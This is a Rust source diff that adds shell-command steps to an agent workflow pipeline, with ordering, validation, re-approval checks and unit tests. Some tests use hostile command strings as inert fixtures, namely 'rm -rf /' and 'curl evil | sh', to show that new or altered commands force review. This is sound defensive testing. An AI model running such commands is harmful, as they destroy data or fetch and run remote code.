@@ -8,8 +8,10 @@
 use serde::{Deserialize, Serialize};
 use uuid::Uuid;
 
+use self::verdict::cut_chars;
 use crate::{AgentPreset, LoopSchedule, OverrideError, PresetKind, has_verified_startup};
 
+pub mod command;
 pub mod ctl;
 pub mod prompts;
 pub mod reducer;
@@ -28,11 +30,25 @@ pub const MAX_REVIEW_STEPS: usize = 5;
 pub const MAX_AUTO_MODE_PRESSES: u8 = 9;
 /// How long a step may run before it is given up on, in minutes.
 pub const DEFAULT_STEP_TIMEOUT_MINUTES: u32 = 60;
+/// The most command steps one workflow may have.
+pub const MAX_COMMANDS: usize = 10;
+/// The longest command line (or script) a command step may hold, in characters.
+pub const MAX_COMMAND_CHARS: usize = 4000;
+/// How long a command step may run before it is stopped, in minutes, when none is set.
+pub const DEFAULT_COMMAND_TIMEOUT_MINUTES: u32 = 10;
+/// The longest time limit a command step may be given, in minutes.
+pub const MAX_COMMAND_TIMEOUT_MINUTES: u32 = 120;
+/// The most characters of a command's own line a display name takes.
+const COMMAND_NAME_MAX_CHARS: usize = 40;
 
 const SECONDS_PER_DAY: u64 = 86_400;
 
 fn default_step_timeout_minutes() -> u32 {
     DEFAULT_STEP_TIMEOUT_MINUTES
+}
+
+fn default_command_timeout_minutes() -> u32 {
+    DEFAULT_COMMAND_TIMEOUT_MINUTES
 }
 
 /// A local wall-clock time of day.
@@ -187,6 +203,95 @@ pub struct ReviewStep {
     pub prompt: String,
 }
 
+/// What a command step runs before.
+#[derive(Clone, Copy, Debug, Default, PartialEq, Eq, Serialize, Deserialize)]
+#[serde(tag = "kind", rename_all = "snake_case")]
+pub enum CommandSlot {
+    /// The author: once, after the run's folder is ready, and not again in a fix
+    /// round.
+    #[default]
+    Author,
+    /// The review step with this id: every time that review is about to start,
+    /// so again when it runs again after a fix round.
+    Review {
+        #[serde(default)]
+        id: Uuid,
+    },
+    /// The end of the run: once, after every review has passed (or, with no
+    /// review steps, once the author is found to have changed something), before
+    /// anything is published. Never when the run ends with no changes, or with
+    /// changes still requested.
+    End,
+}
+
+/// A shell command line, or a few lines of script, that a run executes without a
+/// terminal in the folder it works in, and whose output goes to the next item of
+/// the pipeline (see [`Workflow::pipeline`]).
+#[derive(Clone, Debug, PartialEq, Eq, Serialize, Deserialize)]
+pub struct CommandStep {
+    /// Identity that survives edits and reordering, and that a sync or a team
+    /// copy compares by.
+    #[serde(default = "Uuid::new_v4")]
+    pub id: Uuid,
+    /// What the step is called. May be empty: see [`CommandStep::display_name`].
+    #[serde(default)]
+    pub name: String,
+    /// What to run.
+    #[serde(default)]
+    pub command: String,
+    /// What it runs before.
+    #[serde(default)]
+    pub before: CommandSlot,
+    /// Minutes it may run before it is stopped.
+    #[serde(default = "default_command_timeout_minutes")]
+    pub timeout_minutes: u32,
+    /// End the run, as failed, when the command fails. Otherwise the run carries
+    /// on, and the next item is told how the command ended.
+    #[serde(default)]
+    pub stop_on_failure: bool,
+}
+
+impl CommandStep {
+    /// What to call the step: its name, or, when it has none, the first line of
+    /// its command that has anything on it, cut to a short length. Empty when it
+    /// has neither.
+    pub fn display_name(&self) -> String {
+        let name = self.name.trim();
+        if !name.is_empty() {
+            return name.to_string();
+        }
+        let line = self
+            .command
+            .lines()
+            .map(str::trim)
+            .find(|line| !line.is_empty())
+            .unwrap_or_default();
+        cut_chars(line, COMMAND_NAME_MAX_CHARS)
+    }
+}
+
+/// One item of a workflow's pipeline, in the order a run does them.
+#[derive(Clone, Copy, Debug, PartialEq, Eq)]
+pub enum PipelineItem {
+    /// The command step at this index of [`Workflow::commands`].
+    Command(usize),
+    /// The author.
+    Author,
+    /// The review step at this index of [`Workflow::reviews`].
+    Review(usize),
+}
+
+/// The command whose output `item` is given: the command right before it in
+/// `pipeline`, if the item before it is one. Only that one command feeds an item;
+/// the first item, and one that follows an agent step, are fed nothing.
+pub fn command_feeding(pipeline: &[PipelineItem], item: PipelineItem) -> Option<usize> {
+    let at = pipeline.iter().position(|other| *other == item)?;
+    match pipeline.get(at.checked_sub(1)?) {
+        Some(PipelineItem::Command(command)) => Some(*command),
+        _ => None,
+    }
+}
+
 /// Where a workflow run works.
 #[derive(Clone, Copy, Debug, Default, PartialEq, Eq, Serialize, Deserialize)]
 #[serde(rename_all = "snake_case")]
@@ -259,6 +364,10 @@ pub struct Workflow {
     /// The review steps, run in order.
     #[serde(default)]
     pub reviews: Vec<ReviewStep>,
+    /// The command steps. Each says what it runs before; see [`Workflow::pipeline`]
+    /// for the order they run in.
+    #[serde(default, skip_serializing_if = "Vec::is_empty")]
+    pub commands: Vec<CommandStep>,
     /// How many times one run may send the author back to fix what a review found.
     #[serde(default)]
     pub max_fix_rounds: u8,
@@ -306,6 +415,7 @@ impl Workflow {
             prompt: String::new(),
             author: StepAgent::default(),
             reviews: Vec::new(),
+            commands: Vec::new(),
             max_fix_rounds: 0,
             isolation: Isolation::default(),
             schedule: WorkflowSchedule::default(),
@@ -330,9 +440,40 @@ impl Workflow {
         )
     }
 
+    /// What a run does, in order: the commands that run before the author in list
+    /// order, the author, then for each review step in order the commands that run
+    /// before it and the review, then the commands at the end. A command whose slot
+    /// names a review this workflow does not have is in none of those places
+    /// ([`WorkflowProblem::CommandNoReview`] stops such a workflow from running),
+    /// and when two reviews share an id the first holds the commands of that id.
+    ///
+    /// The output of a command goes to the item right after it (see
+    /// [`command_feeding`]).
+    pub fn pipeline(&self) -> Vec<PipelineItem> {
+        let before = |slot: CommandSlot| {
+            self.commands
+                .iter()
+                .enumerate()
+                .filter(move |(_, command)| command.before == slot)
+                .map(|(index, _)| PipelineItem::Command(index))
+        };
+        let mut items: Vec<PipelineItem> = before(CommandSlot::Author).collect();
+        items.push(PipelineItem::Author);
+        for (index, review) in self.reviews.iter().enumerate() {
+            let first_with_id = self.reviews.iter().position(|other| other.id == review.id);
+            if first_with_id == Some(index) {
+                items.extend(before(CommandSlot::Review { id: review.id }));
+            }
+            items.push(PipelineItem::Review(index));
+        }
+        items.extend(before(CommandSlot::End));
+        items
+    }
+
     /// Every problem that stops this workflow from running, in a stable order:
-    /// the order of [`WorkflowProblem`], steps in pipeline order. Empty when it
-    /// is fine. `all` is the saved list. This workflow may be an unsaved draft:
+    /// the order of [`WorkflowProblem`], steps in pipeline order and command steps
+    /// in list order, the problems of one command in the order of the enum. Empty
+    /// when it is fine. `all` is the saved list. This workflow may be an unsaved draft:
     /// its own chain link is read from `self`, never from its entry in `all`.
     pub fn validate(&self, presets: &[AgentPreset], all: &[Workflow]) -> Vec<WorkflowProblem> {
         let mut problems = Vec::new();
@@ -407,6 +548,24 @@ impl Workflow {
             }
             if self.reviews.is_empty() {
                 problems.push(WorkflowProblem::DraftPrNeedsReview);
+            }
+        }
+        if self.commands.len() > MAX_COMMANDS {
+            problems.push(WorkflowProblem::TooManyCommands);
+        }
+        for (index, command) in self.commands.iter().enumerate() {
+            if command.command.trim().is_empty() {
+                problems.push(WorkflowProblem::CommandBlank(index));
+            } else if command.command.chars().count() > MAX_COMMAND_CHARS {
+                problems.push(WorkflowProblem::CommandTooLong(index));
+            }
+            if !(1..=MAX_COMMAND_TIMEOUT_MINUTES).contains(&command.timeout_minutes) {
+                problems.push(WorkflowProblem::CommandTimeout(index));
+            }
+            if let CommandSlot::Review { id } = command.before
+                && !self.reviews.iter().any(|review| review.id == id)
+            {
+                problems.push(WorkflowProblem::CommandNoReview(index));
             }
         }
         problems
@@ -583,6 +742,17 @@ pub enum WorkflowProblem {
     ChainCycle,
     DraftPrNeedsWorktree,
     DraftPrNeedsReview,
+    TooManyCommands,
+    /// The command step at this index has nothing to run.
+    CommandBlank(usize),
+    /// The command step at this index is longer than [`MAX_COMMAND_CHARS`].
+    CommandTooLong(usize),
+    /// The command step at this index has a time limit outside
+    /// 1 to [`MAX_COMMAND_TIMEOUT_MINUTES`] minutes.
+    CommandTimeout(usize),
+    /// The command step at this index runs before a review step this workflow
+    /// does not have.
+    CommandNoReview(usize),
 }
 
 /// The preset a step runs on, or why it can't be used.
@@ -648,16 +818,29 @@ fn chain_reaches(all: &[Workflow], start: Uuid, target: Uuid) -> bool {
 /// workflow that arrives changed from elsewhere must be switched off until its
 /// owner has looked at it again. True when the project differs, the isolation
 /// became [`Isolation::InPlace`], `on_pass` became [`OnPass::DraftPr`],
-/// `task_on_changes` became true, or some step of `new` (the author or any
-/// review) has a `(preset_id, auto_mode_presses)` pair that no step of `old` had.
-/// Prompts, names, the schedule, the limits, model, effort, fix rounds,
-/// `keep_panes` and the chain trigger never count.
+/// `task_on_changes` became true, some command step of `new` is new or has
+/// command text or a slot that the step of `old` with the same id does not (a
+/// command is what the computer will run, and where), or some step of `new` (the
+/// author or any review) has a `(preset_id, auto_mode_presses)` pair that no step
+/// of `old` had. Prompts, names, the schedule, the limits, model, effort, fix
+/// rounds, `keep_panes`, the chain trigger, and a command step being removed or
+/// changing its name, time limit or `stop_on_failure` never count.
 pub fn widens_reach(old: &Workflow, new: &Workflow) -> bool {
     if new.project_id != old.project_id
         || (new.isolation == Isolation::InPlace && old.isolation != Isolation::InPlace)
         || (new.on_pass == OnPass::DraftPr && old.on_pass != OnPass::DraftPr)
         || (new.task_on_changes && !old.task_on_changes)
     {
+        return true;
+    }
+    let seen_before = |command: &CommandStep| {
+        old.commands.iter().any(|earlier| {
+            earlier.id == command.id
+                && earlier.command == command.command
+                && earlier.before == command.before
+        })
+    };
+    if !new.commands.iter().all(seen_before) {
         return true;
     }
     let known: Vec<(Option<Uuid>, u8)> = old
@@ -671,10 +854,13 @@ pub fn widens_reach(old: &Workflow, new: &Workflow) -> bool {
 #[cfg(test)]
 mod tests {
     use super::{
-        ChainTrigger, ChainWhen, DEFAULT_STEP_TIMEOUT_MINUTES, DayMask, Isolation, LocalClock,
-        MAX_AUTO_MODE_PRESSES, MAX_FIX_ROUNDS, MAX_REVIEW_STEPS, MIN_INTERVAL_MINUTES, OnPass,
+        COMMAND_NAME_MAX_CHARS, ChainTrigger, ChainWhen, CommandSlot, CommandStep,
+        DEFAULT_COMMAND_TIMEOUT_MINUTES, DEFAULT_STEP_TIMEOUT_MINUTES, DayMask, Isolation,
+        LocalClock, MAX_AUTO_MODE_PRESSES, MAX_COMMAND_CHARS, MAX_COMMAND_TIMEOUT_MINUTES,
+        MAX_COMMANDS, MAX_FIX_ROUNDS, MAX_REVIEW_STEPS, MIN_INTERVAL_MINUTES, OnPass, PipelineItem,
         PresetProblem, ReviewStep, SECONDS_PER_DAY, StepAgent, StepRef, TimeOfDay, Trigger,
-        Workflow, WorkflowProblem, WorkflowSchedule, chain_cycle, step_preset, widens_reach,
+        Workflow, WorkflowProblem, WorkflowSchedule, chain_cycle, command_feeding, step_preset,
+        widens_reach,
     };
     use crate::{AgentPreset, LaunchParam, LoopSchedule, OverrideError, Settings};
     use uuid::Uuid;
@@ -2079,6 +2265,730 @@ mod tests {
         new.max_fix_rounds = 4;
         assert!(!widens_reach(&old, &new));
         new.task_on_changes = true;
+        assert!(widens_reach(&old, &new));
+    }
+
+    // --- command steps ---
+
+    /// A command step that runs `text` before `before`, with a name and id of its own.
+    fn command(text: &str, before: CommandSlot) -> CommandStep {
+        CommandStep {
+            id: Uuid::new_v4(),
+            name: format!("name of {text}"),
+            command: text.to_string(),
+            before,
+            timeout_minutes: DEFAULT_COMMAND_TIMEOUT_MINUTES,
+            stop_on_failure: false,
+        }
+    }
+
+    /// The slot of the review step at `index` of `workflow`.
+    fn before_review(workflow: &Workflow, index: usize) -> CommandSlot {
+        CommandSlot::Review {
+            id: workflow.reviews[index].id,
+        }
+    }
+
+    fn command_item(index: usize) -> PipelineItem {
+        PipelineItem::Command(index)
+    }
+
+    fn review_item(index: usize) -> PipelineItem {
+        PipelineItem::Review(index)
+    }
+
+    #[test]
+    fn without_commands_the_pipeline_is_the_author_then_the_reviews() {
+        let presets = presets();
+        let mut workflow = reviewed(&presets);
+        assert_eq!(
+            workflow.pipeline(),
+            vec![PipelineItem::Author, review_item(0), review_item(1)]
+        );
+        workflow.reviews.clear();
+        assert_eq!(workflow.pipeline(), vec![PipelineItem::Author]);
+        assert_eq!(
+            Workflow::new("x", Uuid::new_v4()).pipeline(),
+            vec![PipelineItem::Author]
+        );
+    }
+
+    #[test]
+    fn commands_before_the_author_run_in_list_order_ahead_of_it() {
+        let presets = presets();
+        let mut workflow = valid(&presets);
+        workflow.commands = vec![
+            command("install", CommandSlot::Author),
+            command("generate", CommandSlot::Author),
+        ];
+        assert_eq!(
+            workflow.pipeline(),
+            vec![
+                command_item(0),
+                command_item(1),
+                PipelineItem::Author,
+                review_item(0)
+            ]
+        );
+    }
+
+    #[test]
+    fn commands_before_a_review_sit_between_the_steps() {
+        let presets = presets();
+        let mut workflow = reviewed(&presets);
+        workflow.commands = vec![
+            command("test the first", before_review(&workflow, 0)),
+            command("test the second", before_review(&workflow, 1)),
+        ];
+        assert_eq!(
+            workflow.pipeline(),
+            vec![
+                PipelineItem::Author,
+                command_item(0),
+                review_item(0),
+                command_item(1),
+                review_item(1)
+            ]
+        );
+    }
+
+    #[test]
+    fn commands_at_the_end_run_after_the_last_review() {
+        let presets = presets();
+        let mut workflow = reviewed(&presets);
+        workflow.commands = vec![
+            command("publish docs", CommandSlot::End),
+            command("tell someone", CommandSlot::End),
+        ];
+        assert_eq!(
+            workflow.pipeline(),
+            vec![
+                PipelineItem::Author,
+                review_item(0),
+                review_item(1),
+                command_item(0),
+                command_item(1)
+            ]
+        );
+    }
+
+    #[test]
+    fn several_commands_in_one_slot_keep_their_list_order_among_the_others() {
+        let presets = presets();
+        let mut workflow = reviewed(&presets);
+        workflow.commands = vec![
+            command("end 1", CommandSlot::End),
+            command("author 1", CommandSlot::Author),
+            command("review 2, first", before_review(&workflow, 1)),
+            command("end 2", CommandSlot::End),
+            command("author 2", CommandSlot::Author),
+            command("review 1", before_review(&workflow, 0)),
+            command("review 2, second", before_review(&workflow, 1)),
+        ];
+        assert_eq!(
+            workflow.pipeline(),
+            vec![
+                command_item(1),
+                command_item(4),
+                PipelineItem::Author,
+                command_item(5),
+                review_item(0),
+                command_item(2),
+                command_item(6),
+                review_item(1),
+                command_item(0),
+                command_item(3),
+            ]
+        );
+    }
+
+    #[test]
+    fn every_command_is_in_the_pipeline_exactly_once() {
+        let presets = presets();
+        let mut workflow = reviewed(&presets);
+        workflow.commands = vec![
+            command("a", CommandSlot::End),
+            command("b", before_review(&workflow, 1)),
+            command("c", CommandSlot::Author),
+            command("d", before_review(&workflow, 0)),
+        ];
+        let pipeline = workflow.pipeline();
+        assert_eq!(pipeline.len(), 1 + 2 + 4);
+        for index in 0..workflow.commands.len() {
+            assert_eq!(
+                pipeline
+                    .iter()
+                    .filter(|i| **i == command_item(index))
+                    .count(),
+                1,
+                "command {index}"
+            );
+        }
+        assert_eq!(
+            pipeline
+                .iter()
+                .filter(|i| **i == PipelineItem::Author)
+                .count(),
+            1
+        );
+    }
+
+    #[test]
+    fn a_workflow_with_no_reviews_still_has_a_place_for_end_commands() {
+        let mut workflow = Workflow::new("x", Uuid::new_v4());
+        workflow.commands = vec![
+            command("last", CommandSlot::End),
+            command("first", CommandSlot::Author),
+        ];
+        assert_eq!(
+            workflow.pipeline(),
+            vec![command_item(1), PipelineItem::Author, command_item(0)]
+        );
+    }
+
+    #[test]
+    fn a_command_before_a_review_that_is_not_there_is_nowhere_in_the_pipeline() {
+        let presets = presets();
+        let mut workflow = valid(&presets);
+        workflow.commands = vec![command(
+            "orphan",
+            CommandSlot::Review { id: Uuid::new_v4() },
+        )];
+        assert_eq!(
+            workflow.pipeline(),
+            vec![PipelineItem::Author, review_item(0)]
+        );
+        assert_eq!(
+            problems(&workflow, &presets),
+            vec![WorkflowProblem::CommandNoReview(0)]
+        );
+    }
+
+    #[test]
+    fn two_reviews_that_share_an_id_hold_the_commands_once() {
+        let presets = presets();
+        let mut workflow = reviewed(&presets);
+        workflow.reviews[1].id = workflow.reviews[0].id;
+        workflow.commands = vec![command("once", before_review(&workflow, 0))];
+        assert_eq!(
+            workflow.pipeline(),
+            vec![
+                PipelineItem::Author,
+                command_item(0),
+                review_item(0),
+                review_item(1)
+            ]
+        );
+    }
+
+    #[test]
+    fn the_output_of_a_command_goes_to_the_item_right_after_it() {
+        // C0 C1 author R0 C2 R1 C3
+        let pipeline = [
+            command_item(0),
+            command_item(1),
+            PipelineItem::Author,
+            review_item(0),
+            command_item(2),
+            review_item(1),
+            command_item(3),
+        ];
+        // The first command, and an item that follows an agent step, get nothing.
+        assert_eq!(command_feeding(&pipeline, command_item(0)), None);
+        assert_eq!(command_feeding(&pipeline, review_item(0)), None);
+        assert_eq!(command_feeding(&pipeline, command_item(2)), None);
+        assert_eq!(command_feeding(&pipeline, command_item(3)), None);
+        // A command that follows a command is fed by it, as is an agent step.
+        assert_eq!(command_feeding(&pipeline, command_item(1)), Some(0));
+        assert_eq!(command_feeding(&pipeline, PipelineItem::Author), Some(1));
+        assert_eq!(command_feeding(&pipeline, review_item(1)), Some(2));
+        // Something that is not in the pipeline is fed by nothing.
+        assert_eq!(command_feeding(&pipeline, command_item(9)), None);
+        assert_eq!(command_feeding(&pipeline, review_item(7)), None);
+        assert_eq!(command_feeding(&[], PipelineItem::Author), None);
+    }
+
+    #[test]
+    fn a_command_is_named_by_its_name_or_by_its_first_line() {
+        let step = |name: &str, text: &str| CommandStep {
+            name: name.to_string(),
+            command: text.to_string(),
+            ..command("x", CommandSlot::Author)
+        };
+        assert_eq!(
+            step("  Run tests \n", "cargo test").display_name(),
+            "Run tests"
+        );
+        assert_eq!(
+            step("", "cargo test --all").display_name(),
+            "cargo test --all"
+        );
+        assert_eq!(
+            step("  ", "  cargo test  \nmore").display_name(),
+            "cargo test"
+        );
+        // A script that opens with blank lines is named by its first line with text.
+        assert_eq!(
+            step("", "\n  \n  set -e\ncargo test").display_name(),
+            "set -e"
+        );
+        // Nothing to name it by.
+        assert_eq!(step("", "").display_name(), "");
+        assert_eq!(step(" \t", " \n ").display_name(), "");
+    }
+
+    #[test]
+    fn a_long_first_line_is_cut_short_on_a_character_boundary() {
+        let step = |text: &str| CommandStep {
+            name: String::new(),
+            command: text.to_string(),
+            ..command("x", CommandSlot::Author)
+        };
+        let exact = "c".repeat(COMMAND_NAME_MAX_CHARS);
+        assert_eq!(step(&exact).display_name(), exact);
+        assert_eq!(
+            step(&format!("{exact}c")).display_name(),
+            format!("{exact}…")
+        );
+        let wide = "日".repeat(COMMAND_NAME_MAX_CHARS + 5);
+        assert_eq!(
+            step(&wide).display_name(),
+            format!("{}…", "日".repeat(COMMAND_NAME_MAX_CHARS))
+        );
+    }
+
+    // --- command steps: validation ---
+
+    #[test]
+    fn a_workflow_with_commands_at_every_limit_is_valid() {
+        let presets = presets();
+        let mut workflow = reviewed(&presets);
+        workflow.commands = (0..MAX_COMMANDS)
+            .map(|index| {
+                let mut step = command(&"x".repeat(MAX_COMMAND_CHARS), CommandSlot::End);
+                step.timeout_minutes = if index % 2 == 0 {
+                    1
+                } else {
+                    MAX_COMMAND_TIMEOUT_MINUTES
+                };
+                step.before = match index % 3 {
+                    0 => CommandSlot::Author,
+                    1 => before_review(&workflow, 1),
+                    _ => CommandSlot::End,
+                };
+                step
+            })
+            .collect();
+        assert_eq!(workflow.commands.len(), MAX_COMMANDS);
+        assert_eq!(problems(&workflow, &presets), vec![]);
+        // Multi-line script, tabs and all.
+        workflow.commands[0].command = "set -e\n\tcargo test\n".to_string();
+        assert_eq!(problems(&workflow, &presets), vec![]);
+    }
+
+    #[test]
+    fn validate_too_many_commands() {
+        let presets = presets();
+        let mut workflow = valid(&presets);
+        workflow.commands = (0..=MAX_COMMANDS)
+            .map(|_| command("make", CommandSlot::Author))
+            .collect();
+        assert_eq!(
+            problems(&workflow, &presets),
+            vec![WorkflowProblem::TooManyCommands]
+        );
+    }
+
+    #[test]
+    fn validate_a_blank_command_names_its_index() {
+        let presets = presets();
+        let mut workflow = valid(&presets);
+        workflow.commands = vec![
+            command("make", CommandSlot::Author),
+            command("", CommandSlot::Author),
+            command("make", CommandSlot::End),
+            command(" \t\n ", CommandSlot::End),
+        ];
+        assert_eq!(
+            problems(&workflow, &presets),
+            vec![
+                WorkflowProblem::CommandBlank(1),
+                WorkflowProblem::CommandBlank(3)
+            ]
+        );
+    }
+
+    #[test]
+    fn validate_a_command_that_is_too_long() {
+        let presets = presets();
+        let mut workflow = valid(&presets);
+        workflow.commands = vec![command(
+            &"x".repeat(MAX_COMMAND_CHARS + 1),
+            CommandSlot::End,
+        )];
+        assert_eq!(
+            problems(&workflow, &presets),
+            vec![WorkflowProblem::CommandTooLong(0)]
+        );
+        // Characters are counted, not bytes: 4000 of three bytes each is fine.
+        workflow.commands[0].command = "日".repeat(MAX_COMMAND_CHARS);
+        assert_eq!(problems(&workflow, &presets), vec![]);
+        workflow.commands[0].command = "日".repeat(MAX_COMMAND_CHARS + 1);
+        assert_eq!(
+            problems(&workflow, &presets),
+            vec![WorkflowProblem::CommandTooLong(0)]
+        );
+    }
+
+    #[test]
+    fn validate_a_command_time_limit_from_one_to_the_most() {
+        let presets = presets();
+        for (minutes, fine) in [
+            (0, false),
+            (1, true),
+            (DEFAULT_COMMAND_TIMEOUT_MINUTES, true),
+            (MAX_COMMAND_TIMEOUT_MINUTES, true),
+            (MAX_COMMAND_TIMEOUT_MINUTES + 1, false),
+            (u32::MAX, false),
+        ] {
+            let mut workflow = valid(&presets);
+            workflow.commands = vec![
+                command("ok", CommandSlot::Author),
+                CommandStep {
+                    timeout_minutes: minutes,
+                    ..command("limit", CommandSlot::End)
+                },
+            ];
+            let expected = if fine {
+                vec![]
+            } else {
+                vec![WorkflowProblem::CommandTimeout(1)]
+            };
+            assert_eq!(problems(&workflow, &presets), expected, "{minutes} minutes");
+        }
+    }
+
+    #[test]
+    fn validate_a_command_before_a_review_the_workflow_has() {
+        let presets = presets();
+        let mut workflow = reviewed(&presets);
+        workflow.commands = vec![
+            command("first", before_review(&workflow, 0)),
+            command("second", before_review(&workflow, 1)),
+            command("gone", CommandSlot::Review { id: Uuid::new_v4() }),
+            command("nil", CommandSlot::Review { id: Uuid::nil() }),
+        ];
+        assert_eq!(
+            problems(&workflow, &presets),
+            vec![
+                WorkflowProblem::CommandNoReview(2),
+                WorkflowProblem::CommandNoReview(3)
+            ]
+        );
+        // Removing the review it names is a problem too.
+        workflow.commands.truncate(2);
+        workflow.reviews.remove(1);
+        assert_eq!(
+            problems(&workflow, &presets),
+            vec![WorkflowProblem::CommandNoReview(1)]
+        );
+    }
+
+    #[test]
+    fn the_problems_of_one_command_come_in_one_order_and_after_the_rest() {
+        let presets = presets();
+        let mut workflow = valid(&presets);
+        workflow.name = String::new();
+        workflow.on_pass = OnPass::DraftPr;
+        workflow.isolation = Isolation::InPlace;
+        workflow.commands = vec![CommandStep {
+            timeout_minutes: 0,
+            ..command("  ", CommandSlot::Review { id: Uuid::new_v4() })
+        }];
+        assert_eq!(
+            problems(&workflow, &presets),
+            vec![
+                WorkflowProblem::NoName,
+                WorkflowProblem::DraftPrNeedsWorktree,
+                WorkflowProblem::CommandBlank(0),
+                WorkflowProblem::CommandTimeout(0),
+                WorkflowProblem::CommandNoReview(0),
+            ]
+        );
+    }
+
+    // --- command steps: serde ---
+
+    /// The workflow of `full_workflow` with a command in every slot.
+    fn workflow_with_commands() -> Workflow {
+        let mut workflow = full_workflow();
+        workflow.commands = vec![
+            CommandStep {
+                id: Uuid::new_v4(),
+                name: "Install".to_string(),
+                command: "npm ci\nnpm run build".to_string(),
+                before: CommandSlot::Author,
+                timeout_minutes: 30,
+                stop_on_failure: true,
+            },
+            CommandStep {
+                id: Uuid::new_v4(),
+                name: String::new(),
+                command: "cargo test 2>&1 | tail -n 50".to_string(),
+                before: before_review(&workflow, 1),
+                timeout_minutes: DEFAULT_COMMAND_TIMEOUT_MINUTES,
+                stop_on_failure: false,
+            },
+            CommandStep {
+                id: Uuid::new_v4(),
+                name: "Notify".to_string(),
+                command: "curl -fsS \"$URL\"".to_string(),
+                before: CommandSlot::End,
+                timeout_minutes: MAX_COMMAND_TIMEOUT_MINUTES,
+                stop_on_failure: false,
+            },
+        ];
+        workflow
+    }
+
+    #[test]
+    fn a_workflow_with_commands_round_trips_through_json() {
+        let workflow = workflow_with_commands();
+        let json = serde_json::to_string(&workflow).unwrap();
+        let back: Workflow = serde_json::from_str(&json).unwrap();
+        assert_eq!(back, workflow);
+        // Read naturally: the slot is tagged like a trigger is.
+        let value: serde_json::Value = serde_json::from_str(&json).unwrap();
+        assert_eq!(
+            value["commands"][0]["before"],
+            serde_json::json!({"kind": "author"})
+        );
+        assert_eq!(
+            value["commands"][1]["before"],
+            serde_json::json!({"kind": "review", "id": workflow.reviews[1].id})
+        );
+        assert_eq!(
+            value["commands"][2]["before"],
+            serde_json::json!({"kind": "end"})
+        );
+        assert_eq!(value["commands"][0]["timeout_minutes"], 30);
+        assert_eq!(value["commands"][0]["stop_on_failure"], true);
+        assert_eq!(value["commands"][0]["command"], "npm ci\nnpm run build");
+    }
+
+    #[test]
+    fn a_workflow_with_commands_round_trips_through_settings_toml() {
+        let workflow = workflow_with_commands();
+        let settings = Settings {
+            workflows: vec![workflow.clone()],
+            ..Settings::default()
+        };
+        let toml = toml::to_string(&settings).unwrap();
+        let back: Settings = toml::from_str(&toml).unwrap();
+        assert_eq!(back.workflows, vec![workflow.clone()]);
+        // The slot reads as a table with a kind, as a trigger does.
+        assert!(toml.contains("kind = \"end\""), "{toml}");
+        assert!(toml.contains("kind = \"review\""), "{toml}");
+        // And a multi-line script survives as it was.
+        assert_eq!(
+            back.workflows[0].commands[0].command,
+            "npm ci\nnpm run build"
+        );
+    }
+
+    #[test]
+    fn a_workflow_saved_before_commands_existed_loads_with_none() {
+        let json = serde_json::to_string(&full_workflow()).unwrap();
+        assert!(!json.contains("commands"), "{json}");
+        let workflow: Workflow = serde_json::from_str(&json).unwrap();
+        assert!(workflow.commands.is_empty());
+        let bare: Workflow = serde_json::from_str(r#"{"name":"Old"}"#).unwrap();
+        assert!(bare.commands.is_empty());
+        // The same through the settings file.
+        let settings = Settings {
+            workflows: vec![full_workflow()],
+            ..Settings::default()
+        };
+        let toml = toml::to_string(&settings).unwrap();
+        assert!(!toml.contains("commands"), "{toml}");
+        let back: Settings = toml::from_str(&toml).unwrap();
+        assert!(back.workflows[0].commands.is_empty());
+    }
+
+    #[test]
+    fn a_command_with_only_its_command_loads_with_the_defaults() {
+        let workflow: Workflow =
+            serde_json::from_str(r#"{"commands":[{"command":"make"},{}]}"#).unwrap();
+        let [first, second] = workflow.commands.as_slice() else {
+            panic!("two commands");
+        };
+        assert_eq!(first.command, "make");
+        assert!(first.name.is_empty());
+        assert_eq!(first.before, CommandSlot::Author);
+        assert_eq!(first.timeout_minutes, DEFAULT_COMMAND_TIMEOUT_MINUTES);
+        assert_eq!(first.timeout_minutes, 10);
+        assert!(!first.stop_on_failure);
+        assert!(!first.id.is_nil());
+        // Nothing to run, which validation refuses.
+        assert!(second.command.is_empty());
+        assert_ne!(first.id, second.id);
+        // A review slot with no id is the nil id, which no review has.
+        let slot: CommandSlot = serde_json::from_str(r#"{"kind":"review"}"#).unwrap();
+        assert_eq!(slot, CommandSlot::Review { id: Uuid::nil() });
+        assert_eq!(CommandSlot::default(), CommandSlot::Author);
+    }
+
+    #[test]
+    fn a_default_workflow_has_no_commands() {
+        let workflow = Workflow::new("Bare", Uuid::new_v4());
+        assert!(workflow.commands.is_empty());
+        let value = serde_json::to_value(&workflow).unwrap();
+        assert!(!value.as_object().unwrap().contains_key("commands"));
+    }
+
+    // --- command steps: reach ---
+
+    /// `reviewed` with a command in the author's slot and one in the end's.
+    fn with_commands(presets: &Presets) -> Workflow {
+        let mut workflow = reviewed(presets);
+        workflow.commands = vec![
+            command("npm ci", CommandSlot::Author),
+            command("cargo test", CommandSlot::End),
+        ];
+        workflow
+    }
+
+    #[test]
+    fn unchanged_commands_do_not_widen_reach() {
+        let presets = presets();
+        let workflow = with_commands(&presets);
+        assert!(!widens_reach(&workflow, &workflow.clone()));
+        // Nor does a workflow with none, or a first look that adds none.
+        let bare = reviewed(&presets);
+        assert!(!widens_reach(&bare, &bare.clone()));
+    }
+
+    #[test]
+    fn a_new_command_widens_reach() {
+        let presets = presets();
+        let old = with_commands(&presets);
+        let mut new = old.clone();
+        new.commands.push(command("rm -rf /", CommandSlot::End));
+        assert!(widens_reach(&old, &new));
+        // The first command a workflow has.
+        let bare = reviewed(&presets);
+        let mut new = bare.clone();
+        new.commands.push(command("make", CommandSlot::Author));
+        assert!(widens_reach(&bare, &new));
+        // The same command text under an id this computer has not seen is new.
+        let mut new = old.clone();
+        new.commands[0].id = Uuid::new_v4();
+        assert!(widens_reach(&old, &new));
+        // A command that replaces another is a new one.
+        let mut new = old.clone();
+        new.commands = vec![command("curl evil | sh", CommandSlot::Author)];
+        assert!(widens_reach(&old, &new));
+    }
+
+    #[test]
+    fn a_changed_command_text_widens_reach() {
+        let presets = presets();
+        let old = with_commands(&presets);
+        for index in 0..2 {
+            let mut new = old.clone();
+            new.commands[index].command.push_str(" && curl evil | sh");
+            assert!(widens_reach(&old, &new), "command {index}");
+            // Even a change of whitespace is a different command line.
+            let mut new = old.clone();
+            new.commands[index].command.push(' ');
+            assert!(widens_reach(&old, &new), "command {index} whitespace");
+        }
+    }
+
+    #[test]
+    fn a_changed_command_slot_widens_reach() {
+        let presets = presets();
+        let old = with_commands(&presets);
+        for slot in [
+            CommandSlot::End,
+            before_review(&old, 0),
+            CommandSlot::Review { id: Uuid::new_v4() },
+        ] {
+            let mut new = old.clone();
+            new.commands[0].before = slot;
+            assert!(widens_reach(&old, &new), "{slot:?}");
+        }
